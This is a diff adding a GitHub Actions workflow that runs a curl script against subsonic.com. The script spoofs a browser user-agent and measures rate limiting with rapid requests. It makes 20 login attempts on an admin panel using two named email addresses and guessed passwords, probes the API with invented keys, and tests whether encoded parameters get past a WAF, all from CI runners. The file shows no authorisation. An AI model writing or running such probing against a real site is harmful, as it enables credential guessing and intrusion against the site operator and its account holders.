@@ -1,0 +1,40 @@
+name: probe2
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: volume
+        run: |
+          echo "=== egress ==="
+          curl -s --max-time 10 https://ipinfo.io/json
+          echo
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36'
+          echo "=== 30x GET /fr/ @3/s ==="
+          codes=""
+          for i in $(seq 1 30); do
+            c=$(curl -s -A "$UA" -o /dev/null --max-time 20 -w '%{http_code}:%{time_total}' https://subsonic.com/fr/)
+            codes="$codes $c"; sleep 0.33
+          done
+          echo "$codes"
+          echo "$codes" | tr ' ' '\n' | cut -d: -f1 | sort | uniq -c
+          echo "=== 20x POST /admin2026/index.php/login @3/s ==="
+          for i in $(seq 1 20); do
+            em="epernelle@subsonic.fr"; [ $((i%2)) -eq 0 ] && em="contact@subsonic.com"
+            out=$(curl -s -A "$UA" -c /tmp/cj$i -o /tmp/bl$i -D /tmp/hd$i --max-time 20 -w '%{http_code}:%{size_download}' \
+              -X POST -d "email=$em&password=Probe$i!x" https://subsonic.com/admin2026/index.php/login)
+            echo "try$i $em $out cookie=$(grep -ci 'set-cookie' /tmp/hd$i) loc=$(grep -i '^location:' /tmp/hd$i | tr -d '\r')"
+            sleep 0.33
+          done
+          echo "=== /api oracle ==="
+          for k in xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx abcdefghijklmnopqrstuvwxyz012345 SUB123; do
+            curl -s -o /tmp/api.out -A "$UA" --max-time 15 -w "key=$k code=%{http_code} " -u "$k:" https://subsonic.com/api/
+            head -c 200 /tmp/api.out; echo
+          done
+          echo "=== query string GET (WAF method check) ==="
+          curl -s -A "$UA" -o /dev/null --max-time 20 -w 'search=%{http_code} size=%{size_download}\n' 'https://subsonic.com/fr/recherche?controller=search&s=gaming'
+          curl -s -A "$UA" -o /dev/null --max-time 20 -w 'pctname=%{http_code} size=%{size_download}\n' 'https://subsonic.com/fr/?%71=gaming'
+          echo "=== end egress ==="
+          curl -s --max-time 10 https://ifconfig.me/ip; echo
